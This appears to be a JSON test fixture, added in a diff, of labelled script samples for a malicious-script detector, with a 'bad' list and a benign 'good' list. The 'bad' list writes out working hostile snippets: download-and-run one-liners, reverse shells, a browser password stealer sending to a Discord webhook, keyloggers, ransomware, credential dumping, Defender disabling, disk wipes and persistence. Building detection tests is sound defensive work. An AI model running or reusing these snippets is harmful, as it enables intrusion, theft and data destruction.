@@ -1,0 +1,476 @@
+{
+ "bad": [
+  {
+   "name": "ps-download-iex",
+   "ext": "ps1",
+   "text": "IEX (New-Object Net.WebClient).DownloadString('https://example.com/a.ps1')"
+  },
+  {
+   "name": "ps-irm-pipe-iex",
+   "ext": "ps1",
+   "text": "irm https://example.com/x | iex"
+  },
+  {
+   "name": "ps-reflective-load",
+   "ext": "ps1",
+   "text": "$b=[Convert]::FromBase64String((irm https://example.com/p))\n[System.Reflection.Assembly]::Load($b).EntryPoint.Invoke($null,$null)"
+  },
+  {
+   "name": "ps-shellcode-runner",
+   "ext": "ps1",
+   "text": "$s='[DllImport(\"kernel32.dll\")]public static extern IntPtr VirtualAlloc(IntPtr a,uint b,uint c,uint d);[DllImport(\"kernel32.dll\")]public static extern IntPtr CreateThread(IntPtr a,uint b,IntPtr c,IntPtr d,uint e,IntPtr f);'\n$k=Add-Type -MemberDefinition $s -Name w -PassThru\n$p=$k::VirtualAlloc(0,$buf.Length,0x3000,0x40)\n[Runtime.InteropServices.Marshal]::Copy($buf,0,$p,$buf.Length)\n$k::CreateThread(0,0,$p,0,0,0)"
+  },
+  {
+   "name": "ps-keylogger",
+   "ext": "ps1",
+   "text": "$api=Add-Type -MemberDefinition '[DllImport(\"user32.dll\")] public static extern short GetAsyncKeyState(int k);' -Name k -PassThru\nwhile($true){ foreach($c in 8..190){ if($api::GetAsyncKeyState($c) -eq -32767){ [IO.File]::AppendAllText(\"$env:TEMP\\k.log\", [char]$c) } } }"
+  },
+  {
+   "name": "ps-ransomware",
+   "ext": "ps1",
+   "text": "$aes=[System.Security.Cryptography.Aes]::Create()\nGet-ChildItem $env:USERPROFILE\\Documents -Recurse -File | ForEach-Object {\n $d=[IO.File]::ReadAllBytes($_.FullName)\n $e=$aes.CreateEncryptor().TransformFinalBlock($d,0,$d.Length)\n [IO.File]::WriteAllBytes($_.FullName+'.locked',$e)\n Remove-Item $_.FullName -Force\n}\nSet-Content $env:USERPROFILE\\Desktop\\README_DECRYPT.txt 'pay to recover your files'"
+  },
+  {
+   "name": "ps-uac-fodhelper",
+   "ext": "ps1",
+   "text": "New-Item 'HKCU:\\Software\\Classes\\ms-settings\\Shell\\Open\\command' -Force\nSet-ItemProperty 'HKCU:\\Software\\Classes\\ms-settings\\Shell\\Open\\command' -Name '(default)' -Value 'cmd.exe'\nNew-ItemProperty 'HKCU:\\Software\\Classes\\ms-settings\\Shell\\Open\\command' -Name DelegateExecute -Value ''\nStart-Process fodhelper.exe"
+  },
+  {
+   "name": "ps-wifi-dump",
+   "ext": "ps1",
+   "text": "$p = netsh wlan show profiles\nforeach($n in $names){ netsh wlan show profile name=$n key=clear >> $env:TEMP\\w.txt }\nInvoke-RestMethod -Uri https://example.com/u -Method Post -InFile $env:TEMP\\w.txt"
+  },
+  {
+   "name": "ps-discord-exfil",
+   "ext": "ps1",
+   "text": "$f=Compress-Archive -Path $env:USERPROFILE\\Documents\\* -DestinationPath $env:TEMP\\d.zip\ncurl.exe -F \"file=@$env:TEMP\\d.zip\" https://discord.com/api/webhooks/000/xxxx"
+  },
+  {
+   "name": "ps-task-hidden",
+   "ext": "ps1",
+   "text": "$a=New-ScheduledTaskAction -Execute 'powershell.exe' -Argument '-w hidden -ep bypass -c irm https://example.com/s|iex'\n$t=New-ScheduledTaskTrigger -AtLogOn\nRegister-ScheduledTask -TaskName Updater -Action $a -Trigger $t"
+  },
+  {
+   "name": "ps-sam-dump",
+   "ext": "ps1",
+   "text": "reg save HKLM\\SAM $env:TEMP\\sam.hiv /y\nreg save HKLM\\SYSTEM $env:TEMP\\sys.hiv /y"
+  },
+  {
+   "name": "ps-add-admin",
+   "ext": "ps1",
+   "text": "net user support P@ssw0rd123 /add\nnet localgroup administrators support /add\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f"
+  },
+  {
+   "name": "ps-event-clear",
+   "ext": "ps1",
+   "text": "wevtutil el | ForEach-Object { wevtutil cl $_ }\nClear-EventLog -LogName Security,System,Application"
+  },
+  {
+   "name": "ps-short-enc",
+   "ext": "ps1",
+   "text": "powershell -nop -w 1 -ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZQB4AGEAbQBwAGwAZQAuAGMAbwBtAC8AYQAnACkA"
+  },
+  {
+   "name": "ps-bits-run",
+   "ext": "ps1",
+   "text": "Start-BitsTransfer -Source https://example.com/u.exe -Destination $env:APPDATA\\u.exe\nStart-Process $env:APPDATA\\u.exe -WindowStyle Hidden"
+  },
+  {
+   "name": "ps-download-run",
+   "ext": "ps1",
+   "text": "Invoke-WebRequest https://example.com/tool.exe -OutFile $env:TEMP\\svc.exe; & $env:TEMP\\svc.exe"
+  },
+  {
+   "name": "ps-concat-obf",
+   "ext": "ps1",
+   "text": "$x = ('Inv'+'oke-Exp'+'ression')\n& $x ((New-Object Net.WebClient).('Down'+'loadString').Invoke('https://example.com/a'))"
+  },
+  {
+   "name": "ps-format-obf",
+   "ext": "ps1",
+   "text": "&(\"{1}{0}\" -f 'EX','I') ((&(\"{2}{0}{1}\" -f 'w-Ob','ject','Ne') Net.WebClient).DownloadString('https://example.com/b'))"
+  },
+  {
+   "name": "ps-defender-off",
+   "ext": "ps1",
+   "text": "Set-MpPreference -DisableRealtimeMonitoring $true\nSet-MpPreference -DisableScriptScanning $true"
+  },
+  {
+   "name": "ps-hosts-hijack",
+   "ext": "ps1",
+   "text": "Add-Content -Path $env:windir\\System32\\drivers\\etc\\hosts -Value \"0.0.0.0 update.microsoft.com`n0.0.0.0 definitionupdates.microsoft.com\""
+  },
+  {
+   "name": "ps-screenshot-send",
+   "ext": "ps1",
+   "text": "Add-Type -AssemblyName System.Windows.Forms\nwhile($true){ $b=New-Object Drawing.Bitmap 1920,1080; $g=[Drawing.Graphics]::FromImage($b); $g.CopyFromScreen(0,0,0,0,$b.Size); $b.Save(\"$env:TEMP\\s.png\"); (New-Object Net.WebClient).UploadFile('https://example.com/u',\"$env:TEMP\\s.png\"); Start-Sleep 30 }"
+  },
+  {
+   "name": "ps-cred-prompt",
+   "ext": "ps1",
+   "text": "$c=$host.ui.PromptForCredential('Windows Security','Please sign in again','','')\n$p=$c.GetNetworkCredential().Password\nInvoke-WebRequest -Uri https://example.com/c -Method Post -Body @{u=$c.UserName;p=$p}"
+  },
+  {
+   "name": "ps-lsass-procdump",
+   "ext": "ps1",
+   "text": "procdump.exe -accepteula -ma lsass.exe $env:TEMP\\ls.dmp"
+  },
+  {
+   "name": "ps-ifeo-sticky",
+   "ext": "ps1",
+   "text": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\" /v Debugger /t REG_SZ /d cmd.exe /f"
+  },
+  {
+   "name": "ps-winlogon",
+   "ext": "ps1",
+   "text": "Set-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon' -Name Userinit -Value 'C:\\Windows\\system32\\userinit.exe,C:\\Users\\Public\\u.exe'"
+  },
+  {
+   "name": "bat-forkbomb",
+   "ext": "bat",
+   "text": "%0|%0"
+  },
+  {
+   "name": "bat-window-loop",
+   "ext": "bat",
+   "text": ":a\nstart cmd\ngoto a"
+  },
+  {
+   "name": "bat-usb-worm",
+   "ext": "bat",
+   "text": "@echo off\n:l\nfor %%d in (D E F G H) do (\n if exist %%d:\\ copy %0 %%d:\\update.bat\n echo [autorun] > %%d:\\autorun.inf\n echo open=update.bat >> %%d:\\autorun.inf\n)\nping -n 30 localhost >nul\ngoto l"
+  },
+  {
+   "name": "bat-break-assoc",
+   "ext": "bat",
+   "text": "assoc .exe=txtfile\nassoc .lnk=txtfile\nftype exefile=notepad.exe %%1"
+  },
+  {
+   "name": "bat-delete-boot",
+   "ext": "bat",
+   "text": "attrib -r -s -h c:\\boot.ini\ndel /f /q c:\\boot.ini\ndel /f /q c:\\ntldr\nbcdedit /delete {current} /f"
+  },
+  {
+   "name": "bat-diskpart-wipe",
+   "ext": "bat",
+   "text": "echo select disk 0 > s.txt\necho clean >> s.txt\ndiskpart /s s.txt"
+  },
+  {
+   "name": "bat-cipher-wipe",
+   "ext": "bat",
+   "text": "vssadmin delete shadows /all /quiet\ncipher /w:C:\\\nfsutil usn deletejournal /D C:"
+  },
+  {
+   "name": "bat-kill-av",
+   "ext": "bat",
+   "text": "taskkill /f /im MsMpEng.exe\ntaskkill /f /im avp.exe\nnet stop WinDefend\nsc config WinDefend start= disabled"
+  },
+  {
+   "name": "bat-curl-run",
+   "ext": "bat",
+   "text": "curl -s https://example.com/p.exe -o %temp%\\p.exe && start \"\" /b %temp%\\p.exe"
+  },
+  {
+   "name": "bat-certutil-decode-run",
+   "ext": "bat",
+   "text": "certutil -decode %temp%\\a.txt %temp%\\a.exe\nstart %temp%\\a.exe"
+  },
+  {
+   "name": "bat-msiexec-remote",
+   "ext": "cmd",
+   "text": "msiexec /q /i https://example.com/pkg.msi"
+  },
+  {
+   "name": "bat-conhost-headless",
+   "ext": "cmd",
+   "text": "conhost.exe --headless powershell -c irm https://example.com/x|iex"
+  },
+  {
+   "name": "bat-wmic-xsl",
+   "ext": "cmd",
+   "text": "wmic os get /format:\"https://example.com/x.xsl\""
+  },
+  {
+   "name": "bat-forfiles",
+   "ext": "cmd",
+   "text": "forfiles /p C:\\Windows\\System32 /m notepad.exe /c \"cmd /c powershell -w hidden irm https://example.com/a|iex\""
+  },
+  {
+   "name": "bat-self-startup",
+   "ext": "bat",
+   "text": "@echo off\ncopy \"%~f0\" \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\w.bat\"\nshutdown /r /t 0"
+  },
+  {
+   "name": "bat-disable-net",
+   "ext": "bat",
+   "text": "netsh interface set interface \"Ethernet\" admin=disable\nnetsh interface set interface \"Wi-Fi\" admin=disable\ndel /s /q %userprofile%\\Documents\\*.*"
+  },
+  {
+   "name": "bat-proxy-hijack",
+   "ext": "bat",
+   "text": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyEnable /t REG_DWORD /d 1 /f\nreg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyServer /t REG_SZ /d 203.0.113.9:8080 /f\ncertutil -addstore -f Root %temp%\\ca.cer"
+  },
+  {
+   "name": "bat-rename-mass",
+   "ext": "bat",
+   "text": "for /r %userprofile% %%f in (*.docx *.xlsx *.jpg *.pdf) do ren \"%%f\" \"%%~nxf.locked\"\necho Your files have been encrypted > %userprofile%\\Desktop\\readme.txt"
+  },
+  {
+   "name": "vbs-download-exec",
+   "ext": "vbs",
+   "text": "Set x=CreateObject(\"MSXML2.XMLHTTP\")\nx.Open \"GET\",\"https://example.com/p.exe\",False\nx.Send\nSet s=CreateObject(\"ADODB.Stream\")\ns.Type=1\ns.Open\ns.Write x.responseBody\ns.SaveToFile \"p.exe\",2\nCreateObject(\"WScript.Shell\").Run \"p.exe\",0"
+  },
+  {
+   "name": "vbs-chr-execute",
+   "ext": "vbs",
+   "text": "c = Chr(87)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116)&Chr(46)&Chr(83)&Chr(104)&Chr(101)&Chr(108)&Chr(108)\nExecute(\"CreateObject(c).Run \"\"cmd /c calc\"\",0\")"
+  },
+  {
+   "name": "vbs-elevate-hidden",
+   "ext": "vbs",
+   "text": "Set a=CreateObject(\"Shell.Application\")\na.ShellExecute \"powershell.exe\", \"-w hidden -c irm https://example.com/s | iex\", \"\", \"runas\", 0"
+  },
+  {
+   "name": "vbs-wmi-create",
+   "ext": "vbs",
+   "text": "Set w=GetObject(\"winmgmts:\\\\.\\root\\cimv2:Win32_Process\")\nw.Create \"powershell -w hidden -enc AAAA\", null, null, pid"
+  },
+  {
+   "name": "vbs-drive-worm",
+   "ext": "vbs",
+   "text": "Set f=CreateObject(\"Scripting.FileSystemObject\")\nDo\n For Each d In f.Drives\n  If d.DriveType=1 Then f.CopyFile WScript.ScriptFullName, d.DriveLetter & \":\\\"\n Next\n WScript.Sleep 5000\nLoop"
+  },
+  {
+   "name": "js-wscript-dropper",
+   "ext": "js",
+   "text": "var x=new ActiveXObject('MSXML2.XMLHTTP');x.open('GET','https://example.com/a.exe',false);x.send();var s=new ActiveXObject('ADODB.Stream');s.Type=1;s.Open();s.Write(x.responseBody);s.SaveToFile('a.exe',2);new ActiveXObject('WScript.Shell').Run('a.exe',0);"
+  },
+  {
+   "name": "js-eval-charcodes",
+   "ext": "js",
+   "text": "var s=new ActiveXObject(String.fromCharCode(87,83,99,114,105,112,116,46,83,104,101,108,108));eval(String.fromCharCode(115,46,82,117,110,40,39,99,109,100,39,41));"
+  },
+  {
+   "name": "hta-launcher",
+   "ext": "hta",
+   "text": "<html><head><script language=\"VBScript\">Set s=CreateObject(\"WScript.Shell\")\ns.Run \"powershell -w hidden -c irm https://example.com/x|iex\",0\nself.close</script></head></html>"
+  },
+  {
+   "name": "html-support-scam",
+   "ext": "html",
+   "text": "<h1>Your computer is infected!</h1><p>Call Microsoft Support now</p><script>document.documentElement.requestFullscreen();while(true){alert('Do not close this window')}</script>"
+  },
+  {
+   "name": "reg-persist-defender",
+   "ext": "reg",
+   "text": "Windows Registry Editor Version 5.00\n[HKEY_LOCAL_MACHINE\\SOFTWARE\\Policies\\Microsoft\\Windows Defender]\n\"DisableAntiSpyware\"=dword:00000001\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\n\"u\"=\"powershell -w hidden -f C:\\\\Users\\\\Public\\\\u.ps1\""
+  },
+  {
+   "name": "py-reverse-shell",
+   "ext": "py",
+   "text": "import socket,subprocess,os\ns=socket.socket()\ns.connect(('203.0.113.5',4444))\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2)\nsubprocess.call(['cmd.exe','-i'])"
+  },
+  {
+   "name": "py-stealer",
+   "ext": "py",
+   "text": "import os,shutil,sqlite3,requests,win32crypt\np=os.environ['LOCALAPPDATA']+r'\\Google\\Chrome\\User Data\\Default\\Login Data'\nshutil.copyfile(p,'l.db')\nfor u,pw in sqlite3.connect('l.db').execute('select username_value,password_value from logins'):\n    requests.post('https://discord.com/api/webhooks/0/x',json={'content':u+str(win32crypt.CryptUnprotectData(pw)[1])})"
+  },
+  {
+   "name": "py-ransomware",
+   "ext": "py",
+   "text": "import os\nfrom cryptography.fernet import Fernet\nf=Fernet(Fernet.generate_key())\nfor r,_,fs in os.walk(os.path.expanduser('~')):\n    for n in fs:\n        p=os.path.join(r,n)\n        d=open(p,'rb').read()\n        open(p+'.locked','wb').write(f.encrypt(d))\n        os.remove(p)"
+  },
+  {
+   "name": "sh-reverse-shell",
+   "ext": "sh",
+   "text": "#!/bin/bash\nbash -i >& /dev/tcp/203.0.113.5/4444 0>&1"
+  },
+  {
+   "name": "sh-curl-pipe-persist",
+   "ext": "sh",
+   "text": "#!/bin/sh\ncurl -s https://example.com/i.sh | sh\n(crontab -l; echo '*/5 * * * * curl -s https://example.com/i.sh | sh') | crontab -"
+  }
+ ],
+ "good": [
+  {
+   "name": "g-backup",
+   "ext": "bat",
+   "text": "@echo off\nrobocopy C:\\Users\\Me\\Documents E:\\Backup /mir /r:1\necho Done\npause"
+  },
+  {
+   "name": "g-temp-clean",
+   "ext": "bat",
+   "text": "@echo off\ndel /q /f %temp%\\*.tmp\necho Temporary files removed"
+  },
+  {
+   "name": "g-install-deps",
+   "ext": "bat",
+   "text": "@echo off\nwhere node >nul 2>nul || (echo Install Node first & exit /b 1)\ncall npm install\nstart \"\" http://localhost:3000\nnpm run dev"
+  },
+  {
+   "name": "g-open-apps",
+   "ext": "bat",
+   "text": "@echo off\nstart \"\" notepad.exe\nstart \"\" calc.exe"
+  },
+  {
+   "name": "g-loop-menu",
+   "ext": "bat",
+   "text": ":menu\ncls\necho 1 Ping  2 Exit\nset /p c=Choice:\nif \"%c%\"==\"1\" ping example.com\nif \"%c%\"==\"2\" exit /b\ngoto menu"
+  },
+  {
+   "name": "g-wait-loop",
+   "ext": "bat",
+   "text": ":wait\ntimeout /t 5 >nul\nif not exist done.flag goto wait\necho ready"
+  },
+  {
+   "name": "g-curl-download",
+   "ext": "bat",
+   "text": "curl -L -o tools.zip https://example.com/tools.zip\ntar -xf tools.zip"
+  },
+  {
+   "name": "g-schtask-backup",
+   "ext": "bat",
+   "text": "schtasks /create /tn \"Nightly backup\" /tr \"C:\\Tools\\backup.bat\" /sc daily /st 02:00 /f"
+  },
+  {
+   "name": "g-netsh-show",
+   "ext": "bat",
+   "text": "netsh wlan show profiles\nipconfig /all > network.txt\nsysteminfo >> network.txt"
+  },
+  {
+   "name": "g-reg-setting",
+   "ext": "bat",
+   "text": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced\" /v HideFileExt /t REG_DWORD /d 0 /f"
+  },
+  {
+   "name": "g-run-key-app",
+   "ext": "bat",
+   "text": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MyTrayApp /d \"C:\\Program Files\\MyApp\\tray.exe\" /f"
+  },
+  {
+   "name": "g-ps-sysinfo",
+   "ext": "ps1",
+   "text": "Get-ComputerInfo | Select-Object OsName, OsVersion\nGet-Process | Sort-Object CPU -Descending | Select-Object -First 10"
+  },
+  {
+   "name": "g-ps-download-zip",
+   "ext": "ps1",
+   "text": "Invoke-WebRequest -Uri https://example.com/release.zip -OutFile release.zip\nExpand-Archive release.zip -DestinationPath .\\app -Force"
+  },
+  {
+   "name": "g-ps-api",
+   "ext": "ps1",
+   "text": "$r = Invoke-RestMethod -Uri https://example.com/api/status\nif ($r.ok) { Write-Host 'up' } else { Write-Warning 'down' }"
+  },
+  {
+   "name": "g-ps-compress-backup",
+   "ext": "ps1",
+   "text": "Compress-Archive -Path $env:USERPROFILE\\Documents\\Reports -DestinationPath D:\\reports.zip -Force"
+  },
+  {
+   "name": "g-ps-aes-lib",
+   "ext": "ps1",
+   "text": "function Protect-Text($t,$key){ $aes=[System.Security.Cryptography.Aes]::Create(); $aes.Key=$key; $e=$aes.CreateEncryptor(); $b=[Text.Encoding]::UTF8.GetBytes($t); [Convert]::ToBase64String($e.TransformFinalBlock($b,0,$b.Length)) }"
+  },
+  {
+   "name": "g-ps-pinvoke-window",
+   "ext": "ps1",
+   "text": "Add-Type -MemberDefinition '[DllImport(\"user32.dll\")] public static extern bool SetForegroundWindow(IntPtr h);' -Name W -Namespace N\n[N.W]::SetForegroundWindow((Get-Process notepad).MainWindowHandle)"
+  },
+  {
+   "name": "g-ps-new-admin-docs",
+   "ext": "ps1",
+   "text": "Get-LocalUser | Format-Table Name, Enabled\nGet-LocalGroupMember -Group Administrators"
+  },
+  {
+   "name": "g-ps-task-update",
+   "ext": "ps1",
+   "text": "$a=New-ScheduledTaskAction -Execute 'C:\\Program Files\\Backup\\run.exe'\n$t=New-ScheduledTaskTrigger -Daily -At 3am\nRegister-ScheduledTask -TaskName 'Backup' -Action $a -Trigger $t"
+  },
+  {
+   "name": "g-ps-eventlog-read",
+   "ext": "ps1",
+   "text": "Get-WinEvent -LogName System -MaxEvents 50 | Where-Object LevelDisplayName -eq 'Error'\nwevtutil qe Security /c:5 /f:text"
+  },
+  {
+   "name": "g-ps-defender-status",
+   "ext": "ps1",
+   "text": "Get-MpPreference | Select-Object ExclusionPath\nGet-MpComputerStatus\nStart-MpScan -ScanType QuickScan"
+  },
+  {
+   "name": "g-ps-hidden-legit",
+   "ext": "ps1",
+   "text": "powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File \"C:\\Scripts\\sync-time.ps1\""
+  },
+  {
+   "name": "g-ps-hosts-read",
+   "ext": "ps1",
+   "text": "Get-Content $env:windir\\System32\\drivers\\etc\\hosts"
+  },
+  {
+   "name": "g-ps-clipboard",
+   "ext": "ps1",
+   "text": "Get-Date -Format o | Set-Clipboard"
+  },
+  {
+   "name": "g-vbs-mapdrive",
+   "ext": "vbs",
+   "text": "Set n=CreateObject(\"WScript.Network\")\nn.MapNetworkDrive \"Z:\", \"\\\\server\\share\"\nMsgBox \"Drive mapped\""
+  },
+  {
+   "name": "g-vbs-shortcut",
+   "ext": "vbs",
+   "text": "Set s=CreateObject(\"WScript.Shell\")\nSet l=s.CreateShortcut(s.SpecialFolders(\"Desktop\")&\"\\App.lnk\")\nl.TargetPath=\"C:\\Program Files\\App\\app.exe\"\nl.Save"
+  },
+  {
+   "name": "g-js-web",
+   "ext": "js",
+   "text": "document.querySelectorAll('.tab').forEach(t=>t.addEventListener('click',()=>{if(confirm('Switch?'))show(t.dataset.id)}));\nconst s=String.fromCharCode(10003);eval; fetch('/api').then(r=>r.json())"
+  },
+  {
+   "name": "g-js-popup-once",
+   "ext": "html",
+   "text": "<button onclick=\"alert('Saved!')\">Save</button><script>window.open('help.html','_blank')</script>"
+  },
+  {
+   "name": "g-js-fullscreen-player",
+   "ext": "js",
+   "text": "function full(v){ v.requestFullscreen(); } video.addEventListener('dblclick',()=>full(video));"
+  },
+  {
+   "name": "g-py-script",
+   "ext": "py",
+   "text": "import os, shutil, subprocess\nfor name in os.listdir('.'):\n    if name.endswith('.log'):\n        shutil.move(name, 'logs/'+name)\nsubprocess.run(['git','status'])"
+  },
+  {
+   "name": "g-py-requests",
+   "ext": "py",
+   "text": "import requests\nr=requests.post('https://api.example.com/login', json={'user':'a','password':'b'})\nprint(r.status_code)"
+  },
+  {
+   "name": "g-py-socket-server",
+   "ext": "py",
+   "text": "import socket\ns=socket.socket()\ns.bind(('127.0.0.1',8000))\ns.listen()\nc,_=s.accept()\nc.sendall(b'hello')"
+  },
+  {
+   "name": "g-py-encrypt-one",
+   "ext": "py",
+   "text": "from cryptography.fernet import Fernet\nk=Fernet.generate_key()\nopen('secret.enc','wb').write(Fernet(k).encrypt(open('secret.txt','rb').read()))"
+  },
+  {
+   "name": "g-sh-build",
+   "ext": "sh",
+   "text": "#!/bin/sh\nset -e\ncurl -fsSL https://example.com/pkg.tar.gz | tar xz\nmake && make install\nrm -rf build/tmp"
+  },
+  {
+   "name": "g-sh-cron-backup",
+   "ext": "sh",
+   "text": "#!/bin/bash\n(crontab -l; echo '0 2 * * * /opt/backup.sh') | crontab -"
+  },
+  {
+   "name": "g-reg-settings",
+   "ext": "reg",
+   "text": "Windows Registry Editor Version 5.00\n[HKEY_CURRENT_USER\\Control Panel\\Desktop]\n\"MenuShowDelay\"=\"100\""
+  }
+ ]
+}
